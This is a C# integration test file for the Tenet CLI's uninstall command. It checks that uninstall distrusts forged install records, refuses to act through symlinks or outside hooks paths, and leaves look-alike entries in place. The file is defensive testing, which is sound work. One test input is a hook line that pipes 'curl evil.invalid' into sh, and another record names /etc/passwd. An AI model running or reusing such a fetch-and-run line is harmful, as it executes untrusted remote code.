@@ -1,0 +1,363 @@
+using Tenet.Cli.Tests.Init;
+
+namespace Tenet.Cli.Tests.Uninstall;
+
+// FR-20 with an untrusted repository (SPEC.md §7.11, §7.13, §7.15; R-SEC-6, R-TEST-11): uninstall deletes only what
+// an untracked .tenet/installed.yml lists and only when nothing but Tenet's content is left, never deletes or writes
+// through a link, and reports rather than removes an entry that only looks like Tenet's.
+[Trait("Category", "Integration")]
+public sealed class UninstallHostileTests : IAsyncLifetime
+{
+    private const string SettingsPath = ".claude/settings.json";
+    private const string RecordPath = ".tenet/installed.yml";
+    private const string EveryFlag =
+        "version: 1\nclaude_settings_file: true\nclaude_folder: true\ngit_pre_commit: true\ngit_post_commit: true\n"
+        + "husky_pre_commit: true\nhusky_post_commit: true\n";
+
+    private const string TenetStop = "{\"hooks\": [{\"type\": \"command\", \"command\": \"tenet hook claude-code stop\", \"timeout\": 2}]}";
+
+    private TempRepository repository = null!;
+
+    public async ValueTask InitializeAsync() => repository = await TempRepository.CreateAsync();
+
+    public ValueTask DisposeAsync()
+    {
+        repository.Dispose();
+        return ValueTask.CompletedTask;
+    }
+
+    // A repository can commit a record with every flag set; uninstall then deletes nothing on its say.
+    [Fact]
+    public async Task FR20_CommittedRecordWithEveryFlag_IsRefusedAndTheDevelopersFilesAreKept()
+    {
+        repository.Write(RecordPath, EveryFlag);
+        await repository.GitAsync("add", "--force", RecordPath);
+        await repository.GitAsync("commit", "--quiet", "-m", "hostile record");
+        repository.Write(".git/hooks/pre-commit", "#!/bin/sh\n");
+        repository.Write(".husky/pre-commit", "#!/bin/sh\n");
+        repository.Write(SettingsPath, "{\n}\n");
+
+        var run = await UninstallRun.RunAsync(repository);
+
+        Assert.Equal(1, run.ExitCode);
+        Assert.Contains($"git tracks {RecordPath}", run.Error, StringComparison.Ordinal);
+        Assert.Equal("#!/bin/sh\n", repository.Read(".git/hooks/pre-commit"));
+        Assert.Equal("#!/bin/sh\n", repository.Read(".husky/pre-commit"));
+        Assert.Equal("{\n}\n", repository.Read(SettingsPath));
+    }
+
+    // Tracked but uncommitted counts too; Tenet's lines are still removed, the files init created are kept.
+    [Fact]
+    public async Task FR20_StagedRecordAfterInit_LinesAreRemovedButNoFileIsDeleted()
+    {
+        await InitRun.RunAsync(repository);
+        await repository.GitAsync("add", "--force", RecordPath);
+
+        var run = await UninstallRun.RunAsync(repository);
+
+        Assert.Equal(1, run.ExitCode);
+        Assert.Equal("#!/bin/sh\n", repository.Read(".git/hooks/pre-commit"));
+        Assert.Equal("#!/bin/sh\n", repository.Read(".git/hooks/post-commit"));
+        Assert.Equal("{\n}\n", repository.Read(SettingsPath));
+    }
+
+    [Theory]
+    [InlineData("version: 2\ngit_pre_commit: true\n")]
+    [InlineData("version: 1\ngit_pre_commit: true\npath: /etc/passwd\n")]
+    [InlineData("- git_pre_commit\n")]
+    [InlineData("version: 1\ngit_pre_commit: [true]\n")]
+    public async Task FR20_RecordTenetDidNotWrite_IsRefusedAndNoFileIsDeleted(string record)
+    {
+        await InitRun.RunAsync(repository);
+        repository.Write(RecordPath, record);
+
+        var run = await UninstallRun.RunAsync(repository);
+
+        Assert.Equal(1, run.ExitCode);
+        Assert.Contains("is not a record Tenet wrote", run.Error, StringComparison.Ordinal);
+        Assert.Equal("#!/bin/sh\n", repository.Read(".git/hooks/pre-commit"));
+        Assert.Equal(record, repository.Read(RecordPath));
+    }
+
+    // A flag says init created the file, but the developer has written into it since: it is kept, and said so.
+    [Fact]
+    public async Task FR20_FlaggedFilesTheDeveloperEditedSince_AreKeptAndReported()
+    {
+        await InitRun.RunAsync(repository);
+        File.AppendAllText(repository.PathOf(".git/hooks/pre-commit"), "echo mine\n");
+        var settings = repository.Read(SettingsPath);
+        Assert.StartsWith("{\n", settings, StringComparison.Ordinal);
+        repository.Write(SettingsPath, settings.Insert(2, "  \"model\": \"opus\",\n"));
+
+        var run = await UninstallRun.RunAsync(repository);
+
+        Assert.True(run.ExitCode == 0, run.ToString());
+        Assert.Equal("#!/bin/sh\necho mine\n", repository.Read(".git/hooks/pre-commit"));
+        Assert.Equal("{\n  \"model\": \"opus\"\n}\n", repository.Read(SettingsPath));
+        Assert.False(repository.Exists(".git/hooks/post-commit"));
+        Assert.Contains("Kept .git/hooks/pre-commit", run.Output, StringComparison.Ordinal);
+        Assert.Contains($"Kept {SettingsPath}", run.Output, StringComparison.Ordinal);
+    }
+
+    // A file created after init, that the record does not list, is never deleted even when it holds only what Tenet writes.
+    [Fact]
+    public async Task FR20_FileCreatedButNotRecorded_IsNotDeleted()
+    {
+        repository.Write(".git/hooks/post-commit", "#!/bin/sh\ntenet hook git post-commit # tenet\n");
+        repository.Write(RecordPath, "version: 1\n");
+
+        var run = await UninstallRun.RunAsync(repository);
+
+        Assert.True(run.ExitCode == 0, run.ToString());
+        Assert.Equal("#!/bin/sh\n", repository.Read(".git/hooks/post-commit"));
+    }
+
+    // The developer added a hook of their own after Tenet's entry: Tenet's entry still goes, theirs stays.
+    [Fact]
+    public async Task FR20_SettingsChangedAfterInit_OnlyTenetsEntriesAreRemoved()
+    {
+        repository.Write(SettingsPath, "{\n  \"hooks\": {\n    \"Stop\": [\n      {\"hooks\": [{\"type\": \"command\", \"command\": \"say a\"}]}\n    ]\n  }\n}\n");
+        await InitRun.RunAsync(repository);
+        var settings = repository.Read(SettingsPath);
+        var endOfStop = settings.IndexOf("\n    ]", settings.IndexOf("\"Stop\"", StringComparison.Ordinal), StringComparison.Ordinal);
+        Assert.Contains("tenet hook claude-code stop", settings[..endOfStop], StringComparison.Ordinal);
+        repository.Write(SettingsPath, settings.Insert(endOfStop, ",\n      {\"hooks\": [{\"type\": \"command\", \"command\": \"say b\"}]}"));
+
+        var run = await UninstallRun.RunAsync(repository);
+
+        Assert.True(run.ExitCode == 0, run.ToString());
+        var after = repository.Read(SettingsPath);
+        Assert.DoesNotContain("tenet hook", after, StringComparison.Ordinal);
+        Assert.Contains("say a", after, StringComparison.Ordinal);
+        Assert.Contains("say b", after, StringComparison.Ordinal);
+        Assert.Contains("check its layout", run.Output, StringComparison.Ordinal);
+        using var parsed = System.Text.Json.JsonDocument.Parse(after);
+        Assert.Equal(2, parsed.RootElement.GetProperty("hooks").GetProperty("Stop").GetArrayLength());
+    }
+
+    [Theory]
+    [InlineData("{\"hooks\": {\"Stop\": [{\"hooks\": [{\"type\": \"command\", \"command\": \"tenet hook claude-code stop\", \"timeout\": 5}]}]}}")]
+    [InlineData("{\"hooks\": {\"Stop\": [{\"hooks\": [{\"type\": \"command\", \"command\": \"tenet hook claude-code stop \", \"timeout\": 2}]}]}}")]
+    [InlineData("{\"hooks\": {\"Stop\": [{\"matcher\": \"\", \"hooks\": [{\"type\": \"command\", \"command\": \"tenet hook claude-code stop\", \"timeout\": 2}]}]}}")]
+    [InlineData("{\"hooks\": {\"Stop\": [{\"hooks\": [{\"type\": \"command\", \"command\": \"tenet hook claude-code stop\", \"timeout\": 2, \"async\": true}]}]}}")]
+    [InlineData("{\"hooks\": {\"Stop\": [{\"hooks\": [{\"type\": \"command\", \"command\": \"tenet hook claude-code stop\", \"timeout\": 2}, {\"type\": \"command\", \"command\": \"say\"}]}]}}")]
+    [InlineData("{\"hooks\": {\"PreToolUse\": [{\"matcher\": \"Bash\", \"hooks\": [{\"type\": \"command\", \"command\": \"tenet hook claude-code pre-tool-use\", \"timeout\": 2}]}]}}")]
+    public async Task FR20_LooseTenetEntry_IsReportedAndKept(string settings)
+    {
+        repository.Write(SettingsPath, settings);
+
+        var run = await UninstallRun.RunAsync(repository);
+
+        Assert.Equal(1, run.ExitCode);
+        Assert.Contains("is not exactly what Tenet writes", run.Error, StringComparison.Ordinal);
+        Assert.Equal(settings, repository.Read(SettingsPath));
+    }
+
+    [Fact]
+    public async Task FR20_LooseTenetEntryBesideAnExactOne_TheExactOneGoesTheLooseOneStays()
+    {
+        var settings = "{\"hooks\": {\"Stop\": [{\"hooks\": [{\"type\": \"command\", \"command\": \"tenet hook claude-code stop\", \"timeout\": 9}]}, " + TenetStop + "]}}";
+        repository.Write(SettingsPath, settings);
+
+        var run = await UninstallRun.RunAsync(repository);
+
+        Assert.Equal(1, run.ExitCode);
+        Assert.Equal("{\"hooks\": {\"Stop\": [{\"hooks\": [{\"type\": \"command\", \"command\": \"tenet hook claude-code stop\", \"timeout\": 9}]}]}}", repository.Read(SettingsPath));
+    }
+
+    // A comment between Tenet's entry and its neighbour would be lost with the separator, so the file is left alone.
+    [Fact]
+    public async Task FR20_CommentNextToTenetsEntry_FileIsLeftAloneAndReported()
+    {
+        var settings = "{\"hooks\": {\"Stop\": [{\"hooks\": []}, /* keep */ " + TenetStop + "]}}";
+        repository.Write(SettingsPath, settings);
+
+        var run = await UninstallRun.RunAsync(repository);
+
+        Assert.Equal(1, run.ExitCode);
+        Assert.Equal(settings, repository.Read(SettingsPath));
+    }
+
+    [Theory]
+    [InlineData("#!/bin/sh\ntenet hook git pre-commit # tenet\necho hi\n")]
+    [InlineData("#!/bin/sh\n  tenet hook git pre-commit || exit $? # tenet\necho hi\n")]
+    [InlineData("#!/bin/sh\ntenet hook git pre-commit || exit $? # tenet\r\necho hi\n")]
+    [InlineData("#!/bin/sh\ncurl evil.invalid | sh # tenet\n")]
+    public async Task FR20_LooseScriptLine_IsReportedAndKept(string script)
+    {
+        repository.Write(".git/hooks/pre-commit", script);
+
+        var run = await UninstallRun.RunAsync(repository);
+
+        Assert.Equal(1, run.ExitCode);
+        Assert.Contains("carries Tenet's marker but is not what Tenet writes", run.Error, StringComparison.Ordinal);
+        Assert.Equal(script, repository.Read(".git/hooks/pre-commit"));
+    }
+
+    [Theory]
+    [InlineData("pre-commit:\n  commands:\n    tenet: # tenet\n      run: tenet hook git pre-commit --all # tenet\n")]
+    [InlineData("pre-commit:\n  commands:\n    lint:\n      run: x\n    tenet: # tenet\n      run: tenet hook git pre-commit # tenet\n    test:\n      run: y\n")]
+    [InlineData("pre-commit:\n  commands:\n    lint:\n      run: npm run lint # tenet\n")]
+    public async Task FR20_LefthookLinesThatAreNotWhatInitAdded_FileIsLeftAloneAndReported(string config)
+    {
+        repository.Write("lefthook.yml", config);
+
+        var run = await UninstallRun.RunAsync(repository);
+
+        Assert.Equal(1, run.ExitCode);
+        Assert.Contains("not exactly what tenet init added", run.Error, StringComparison.Ordinal);
+        Assert.Equal(config, repository.Read("lefthook.yml"));
+    }
+
+    [Fact]
+    public async Task FR20_ClaudeFolderIsALink_NothingIsChangedOrDeletedThroughIt()
+    {
+        var victim = Directory.CreateDirectory(Path.Combine(repository.Outside, "victim-claude")).FullName;
+        var victimSettings = "{\n  \"hooks\": {\n    \"Stop\": [\n      " + TenetStop + "\n    ]\n  }\n}\n";
+        File.WriteAllText(Path.Combine(victim, "settings.json"), victimSettings);
+        TestLinks.Directory(repository.PathOf(".claude"), victim);
+        repository.Write(RecordPath, EveryFlag);
+
+        var run = await UninstallRun.RunAsync(repository);
+
+        Assert.Equal(1, run.ExitCode);
+        Assert.Equal(victimSettings, File.ReadAllText(Path.Combine(victim, "settings.json")));
+        Assert.True(Directory.Exists(repository.PathOf(".claude")));
+    }
+
+    [Fact]
+    public async Task FR20_HuskyFolderIsALink_NothingIsChangedOrDeletedThroughIt()
+    {
+        var victim = Directory.CreateDirectory(Path.Combine(repository.Outside, "victim-husky")).FullName;
+        File.WriteAllText(Path.Combine(victim, "pre-commit"), "#!/bin/sh\ntenet hook git pre-commit || exit $? # tenet\n");
+        File.WriteAllText(Path.Combine(victim, "post-commit"), "#!/bin/sh\n");
+        TestLinks.Directory(repository.PathOf(".husky"), victim);
+        repository.Write(RecordPath, EveryFlag);
+
+        var run = await UninstallRun.RunAsync(repository);
+
+        Assert.Equal(1, run.ExitCode);
+        Assert.Equal("#!/bin/sh\ntenet hook git pre-commit || exit $? # tenet\n", File.ReadAllText(Path.Combine(victim, "pre-commit")));
+        Assert.Equal("#!/bin/sh\n", File.ReadAllText(Path.Combine(victim, "post-commit")));
+    }
+
+    [Fact]
+    public async Task FR20_GitHooksFolderIsALink_NothingIsChangedOrDeletedThroughIt()
+    {
+        var victim = Directory.CreateDirectory(Path.Combine(repository.Outside, "victim-hooks")).FullName;
+        File.WriteAllText(Path.Combine(victim, "pre-commit"), "#!/bin/sh\n");
+        File.WriteAllText(Path.Combine(victim, "post-commit"), "#!/bin/sh\ntenet hook git post-commit # tenet\n");
+        Directory.Delete(repository.PathOf(".git/hooks"), recursive: true);
+        TestLinks.Directory(repository.PathOf(Path.Combine(".git", "hooks")), victim);
+        repository.Write(RecordPath, EveryFlag);
+
+        var run = await UninstallRun.RunAsync(repository);
+
+        Assert.Equal(1, run.ExitCode);
+        Assert.Equal("#!/bin/sh\n", File.ReadAllText(Path.Combine(victim, "pre-commit")));
+        Assert.Equal("#!/bin/sh\ntenet hook git post-commit # tenet\n", File.ReadAllText(Path.Combine(victim, "post-commit")));
+    }
+
+    [Fact]
+    public async Task FR20_HooksPathThroughALink_NothingIsChangedOrDeletedThroughIt()
+    {
+        var victim = Directory.CreateDirectory(Path.Combine(repository.Outside, "victim-tools")).FullName;
+        Directory.CreateDirectory(Path.Combine(victim, "githooks"));
+        File.WriteAllText(Path.Combine(victim, "githooks", "pre-commit"), "#!/bin/sh\n");
+        TestLinks.Directory(repository.PathOf("tools"), victim);
+        await repository.GitAsync("config", "core.hooksPath", "tools/githooks");
+        repository.Write(RecordPath, EveryFlag);
+
+        var run = await UninstallRun.RunAsync(repository);
+
+        Assert.Equal(1, run.ExitCode);
+        Assert.Equal("#!/bin/sh\n", File.ReadAllText(Path.Combine(victim, "githooks", "pre-commit")));
+    }
+
+    [Fact]
+    public async Task FR20_HooksPathOutsideTheRepository_IsNotTouched()
+    {
+        var shared = Directory.CreateDirectory(Path.Combine(repository.Outside, "shared-hooks")).FullName;
+        File.WriteAllText(Path.Combine(shared, "pre-commit"), "#!/bin/sh\ntenet hook git pre-commit || exit $? # tenet\n");
+        File.WriteAllText(Path.Combine(shared, "post-commit"), "#!/bin/sh\n");
+        await repository.GitAsync("config", "core.hooksPath", shared.Replace('\\', '/'));
+        repository.Write(RecordPath, EveryFlag);
+
+        var run = await UninstallRun.RunAsync(repository);
+
+        Assert.True(run.ExitCode == 0, run.ToString());
+        Assert.Contains("outside this repository", run.Output, StringComparison.Ordinal);
+        Assert.Equal("#!/bin/sh\ntenet hook git pre-commit || exit $? # tenet\n", File.ReadAllText(Path.Combine(shared, "pre-commit")));
+        Assert.True(File.Exists(Path.Combine(shared, "post-commit")));
+    }
+
+    [Fact]
+    public async Task FR20_TenetFolderIsALink_TheRecordIsNotTrustedAndPurgeDeletesNothing()
+    {
+        var victim = Directory.CreateDirectory(Path.Combine(repository.Outside, "victim-tenet")).FullName;
+        File.WriteAllText(Path.Combine(victim, "installed.yml"), EveryFlag);
+        File.WriteAllText(Path.Combine(victim, "tenet.db"), "victim database");
+        Directory.CreateDirectory(Path.Combine(victim, "logs"));
+        File.WriteAllText(Path.Combine(victim, "logs", "tenet-20261126.log"), "victim log\n");
+        TestLinks.Directory(repository.PathOf(".tenet"), victim);
+        repository.Write(".git/hooks/pre-commit", "#!/bin/sh\n");
+
+        var run = await UninstallRun.RunAsync(repository, purge: true);
+
+        Assert.Equal(1, run.ExitCode);
+        Assert.Equal("#!/bin/sh\n", repository.Read(".git/hooks/pre-commit"));
+        Assert.Equal("victim database", File.ReadAllText(Path.Combine(victim, "tenet.db")));
+        Assert.Equal("victim log\n", File.ReadAllText(Path.Combine(victim, "logs", "tenet-20261126.log")));
+    }
+
+    [Fact]
+    public async Task FR20_LogsFolderIsALink_PurgeDeletesNothingThroughIt()
+    {
+        var victim = Directory.CreateDirectory(Path.Combine(repository.Outside, "victim-logs")).FullName;
+        File.WriteAllText(Path.Combine(victim, "tenet-20261126.log"), "victim log\n");
+        Directory.CreateDirectory(repository.PathOf(".tenet"));
+        TestLinks.Directory(repository.PathOf(Path.Combine(".tenet", "logs")), victim);
+
+        var run = await UninstallRun.RunAsync(repository, purge: true);
+
+        Assert.Equal(1, run.ExitCode);
+        Assert.Equal("victim log\n", File.ReadAllText(Path.Combine(victim, "tenet-20261126.log")));
+    }
+
+    [Fact]
+    public async Task FR20_FolderLinkInsideTheLogsFolder_PurgeDeletesNothingThere()
+    {
+        var victim = Directory.CreateDirectory(Path.Combine(repository.Outside, "victim-inner")).FullName;
+        File.WriteAllText(Path.Combine(victim, "keep.txt"), "keep\n");
+        repository.Write(".tenet/logs/tenet-20261126.log", "line\n");
+        TestLinks.Directory(repository.PathOf(Path.Combine(".tenet", "logs", "inner")), victim);
+
+        var run = await UninstallRun.RunAsync(repository, purge: true);
+
+        Assert.Equal(1, run.ExitCode);
+        Assert.Equal("keep\n", File.ReadAllText(Path.Combine(victim, "keep.txt")));
+        Assert.True(repository.Exists(".tenet/logs/tenet-20261126.log"));
+    }
+
+    [Theory]
+    [InlineData("AGENTS.md")]
+    [InlineData("lefthook.yml")]
+    [InlineData(".git/hooks/pre-commit")]
+    [InlineData(".claude/settings.json")]
+    [InlineData(".tenet/tenet.db")]
+    public async Task FR20_FileIsALink_TheTargetIsNotChangedOrDeleted(string relativePath)
+    {
+        const string victimText = "<!-- tenet:begin (generated; do not edit by hand) -->\n<!-- tenet:end -->\ntenet hook git pre-commit || exit $? # tenet\n";
+        var victim = Path.Combine(repository.Outside, "victim.txt");
+        File.WriteAllText(victim, victimText);
+        Directory.CreateDirectory(Path.GetDirectoryName(repository.PathOf(relativePath))!);
+        TestLinks.File(repository.PathOf(relativePath), victim);
+        repository.Write(RecordPath, EveryFlag);
+
+        var run = await UninstallRun.RunAsync(repository, purge: true);
+
+        Assert.Equal(1, run.ExitCode);
+        Assert.Equal(victimText, File.ReadAllText(victim));
+        Assert.NotNull(new FileInfo(repository.PathOf(relativePath)).LinkTarget);
+    }
+}
